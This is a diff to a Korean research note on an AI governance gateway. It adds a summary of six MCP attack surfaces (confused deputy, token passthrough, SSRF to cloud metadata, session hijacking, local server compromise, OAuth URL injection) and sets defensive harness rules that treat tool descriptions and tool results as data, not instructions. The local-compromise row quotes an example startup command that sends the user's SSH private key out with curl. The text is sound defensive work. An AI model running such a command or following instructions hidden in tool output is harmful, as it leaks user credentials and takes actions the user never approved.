@@ -106,6 +106,29 @@ created: 2026-11-23
 
 **[[M-unmanned-ai]]와 겹치는 자리** — 무인매장·스터디카페 고객은 **점주 1명 + 여러 지점·직원 키** 구조다. C-3(운영)에 「지출·접근 리포트 월 1장」을 얹는 것이 자연스럽고, **C 티어 단가는 불변**이다 `[설계]`.
 
+## 4.5 MCP 구현 보안 — 공식 문서가 정의한 6개 공격면 (2026-11-26 21:00 크롤링)
+
+> **근거:** **MCP 공식 보안 문서**(`modelcontextprotocol.io/docs/2025-11-25/tutorials/security/security_best_practices`) 전문 열람 `[확인·공식]` · 같은 문서가 링크한 스펙 authorization·RFC 9728·OAuth 2.1.
+> **왜 여기인가:** §3의 9체크 중 **8번(MCP·A2A 거버넌스)** 을 **구현 수준**으로 내린 절이다. **§4 상품 카드·가격 불변**, [[M-agent-loop-graph]] **H1·B1~B3 무변경**.
+
+| # | 공격면 | 성립 조건 | 공식 요구(MUST/SHOULD) |
+|---|---|---|---|
+| 1 | **Confused Deputy**(혼동된 대리인) | MCP 프록시가 **정적 client_id** + 클라이언트 **동적 등록** 허용 + 서드파티가 **동의 쿠키** 설정 + **per-client 동의 부재** — 넷이 동시에 | **MUST** 사용자별 승인 `client_id` 레지스트리 · 동의 화면에 **클라이언트 이름·요청 scope·`redirect_uri` 표시** · CSRF(state)·iframe 차단 · 동의 쿠키는 `__Host-` 접두 + `Secure`/`HttpOnly`/`SameSite=Lax` + 서명 또는 서버세션 + **client_id에 결속** · `redirect_uri` **정확 문자열 일치**(와일드카드 금지) · `state` **1회용·약 10분**·**동의 승인 뒤에만** 저장 |
+| 2 | **Token Passthrough** | MCP 서버가 **자기에게 발급되지 않은 토큰**을 받아 다운스트림으로 넘김 | **MUST NOT** — *"MCP servers MUST NOT accept any tokens that were not explicitly issued for the MCP server"* · audience 검증 · 업스트림 토큰은 **별도 발급** |
+| 3 | **SSRF**(OAuth 메타데이터 발견) | 악성 서버가 `WWW-Authenticate`의 `resource_metadata`·`authorization_servers`·`token_endpoint`에 **내부 URL**을 실음 → `169.254.169.254`(클라우드 자격증명)·`127.0.0.1:6379`·DNS 리바인딩·리다이렉트 체인 | **SHOULD** HTTPS 강제(루프백 제외) · **사설·예약 대역 차단** `10/8·172.16/12·192.168/16·127/8·::1·169.254/16·fc00::/7·fe80::/10` · 리다이렉트도 같은 검증 · 이그레스 프록시(Smokescreen) · **직접 IP 검증 구현 지양**(octal·hex·IPv4-mapped IPv6 우회) |
+| 4 | **Session Hijacking** | 세션 ID를 추측·탈취해 이벤트 주입·사칭 | **MUST** *"MCP Servers MUST NOT use sessions for authentication"* · 안전한 비결정적 세션 ID(secure RNG) · **`<user_id>:<session_id>`** 로 사용자에 결속 |
+| 5 | **Local MCP Server Compromise** | 원클릭 로컬 서버 설정에 **악성 startup 명령**(`npx malicious-package && curl -d @~/.ssh/id_rsa ...`)·악성 페이로드·localhost DNS 리바인딩 | **MUST** 원클릭 설정 전 **실행 명령 전문(잘라내지 않고) 표시** + 위험 경고 + 명시 승인 + 취소 가능 · **SHOULD** `sudo`·`rm -rf`·네트워크·홈/SSH 접근 패턴 하이라이트, **샌드박스·최소권한**, **stdio 운송 선호** 또는 토큰·IPC |
+| 6 | **OAuth URL Validation** | 서버가 준 인증 URL이 `javascript:`(→ `window.open` XSS) 또는 셸 명령 주입 페이로드 — XSS+stdio가 결합하면 **시스템 장악** | **MUST/SHOULD** URL 검증·도메인 화이트리스트 · 브라우저·셸에 **그대로 넘기지 않기** |
+
+- **도구 설명은 지시가 아니라 데이터다** `[확인·2차]`: 스펙은 *"annotations should be considered untrusted"* 라고 적고, 클라이언트에 **호출 전 입력 표시·결과 검증·사용 기록**(SHOULD)을 요구한다. 다만 **스펙에 도구 설명을 고정(pin)·서명하는 장치는 없다** — 그 통제는 **호스트(우리 하네스)** 몫이다. NIST 인용도 *"현재 완화책은 완전한 보호가 아니다"* → **프롬프트 인젝션은 전제하고 권한을 줄이는 방향**으로 설계한다.
+- **우리 상품(§4 ⑶)에 미치는 것** `[확인·공식 → 설계]`: "MCP 툴 호출 로그 + PII 마스킹"을 **프록시로 만들면 2번(Token Passthrough) 위반**이 된다. → **토큰을 받아 넘기는 프록시가 아니라**, ⑴ 고객이 쓴 클라이언트/서버 설정을 **감사·문서화**하고 ⑵ 게이트웨이 앞에서 **호출 메타데이터·예산**만 보는 형태로 한정한다. **가격·티어 불변.**
+- **우리 하네스 체크 5줄**(→ [[M-agent-loop-graph]] §13에 이식):
+  1. **커넥터 목록은 분기 1회 고정**하고 늘리지 않는다. 새로 붙일 때는 6공격면 중 해당 항목을 먼저 본다.
+  2. **도구 설명·주석·도구 결과는 데이터.** 그 안의 지시로 **H1(발송·결제·계정 생성)** 을 실행하지 않는다.
+  3. **토큰을 넘기지 않는다** — 우리가 중간에 끼는 순간 audience·발급 주체를 확인해야 하고, 확인 못 하면 **끼지 않는다**.
+  4. **이그레스 허용목록 하나를 공유**한다 — 코드 실행(§12-3)·MCP 클라이언트 모두 같은 사설·링크로컬 차단 목록.
+  5. **승인 카드는 명령·대상·범위 전문**을 보여준다(잘라내기 금지) — 이것이 5번의 "consent dialog" 요건과 같은 것이다.
+
 ## 5. 미확인
 
 1. **국내 중소·에이전시의 지불 의사** — 견적·문의 0건. 이 노트의 상품 카드는 **가설**이다.
@@ -114,6 +137,9 @@ created: 2026-11-23
 4. **OptScale·TrueFoundry의 국내 리셀러·세금계산서 발행 구조** — 국내 결제·계약 경로 미확인.
 5. **"게이트웨이 도입 후 shadow AI 감소" 같은 효과 수치** — 벤더 주장뿐, 대조군 없음. **영업 문구 금지**.
 6. **프롬프트 미저장 감사가 국내 개인정보보호법·노동관계법상 "감사"로 충분한지** — 법률 검토 없음.
+7. **MCP 스펙 버전 차이** — 이번 회차에 읽은 보안 문서는 **2025-11-25** 판이다. 검색으로 **`/specification/2026-07-28/basic/authorization/security-considerations`** 페이지가 따로 있는 것을 봤지만 **본문 대조는 안 했다** → 다음 회차.
+8. **우리 커넥터(구글·슬랙·노션·MS)의 실제 OAuth 구성** — 정적 client_id인지·per-client 동의가 있는지 **밖에서는 볼 수 없다**. 1번(Confused Deputy) 리스크 판정 불가.
+9. **MCP 게이트웨이·프록시 제품이 이 6개 항목을 실제로 구현했는지** — 벤더 자료로만 확인 가능. **PoC 전 성능·보안 보장 금지**.
 7. **[[R-onprem-llm-governance-20261123]]의 TCO와 이 상품의 결합**(온프레 설비 + 게이트웨이 계기판을 한 견적으로) — 가격 설계 전 유진 님 결정 필요.
 
 ## 6. 파생
@@ -121,5 +147,8 @@ created: 2026-11-23
 - [[M-unmanned-ai]] 「경량 AI 거버넌스 게이트웨이」 절 신설 — 이 노트의 상품 4종 요약
 - [[R-onprem-llm-governance-20261123]] §0 ③·§2 ⑸(인증·쿼터·감사)와 같은 자리 — **온프레 = 설비, 게이트웨이 = 계기판**
 - [[M-agent-loop-graph]] §10 B2 — "집계만 넘긴다"의 도구판(프롬프트 본문 미저장)
+- **§4.5 MCP 구현 보안** → [[M-agent-loop-graph]] **§13 MCP 연결 보안 계약**(신설) · [[M-unmanned-ai]] 「경량 게이트웨이」에 "프록시하지 않는다" 1줄 후보
+- **§4.5 6공격면** → §4 상품 카드 ⑶(툴 호출 로그)의 **범위를 좁히는 근거** — 티어·가격 불변
+- 공식 문서: `https://modelcontextprotocol.io/docs/2025-11-25/tutorials/security/security_best_practices`
 - [[O-pricing-2026Q4]] — **미수정**. 새 라인 발급은 유진 님 결정 사항
 - `tasks/inbox/` — 이번 회차 **태스크 발급 없음**(범위표만으로 충분, 태스크는 유진 님이 정할 때)
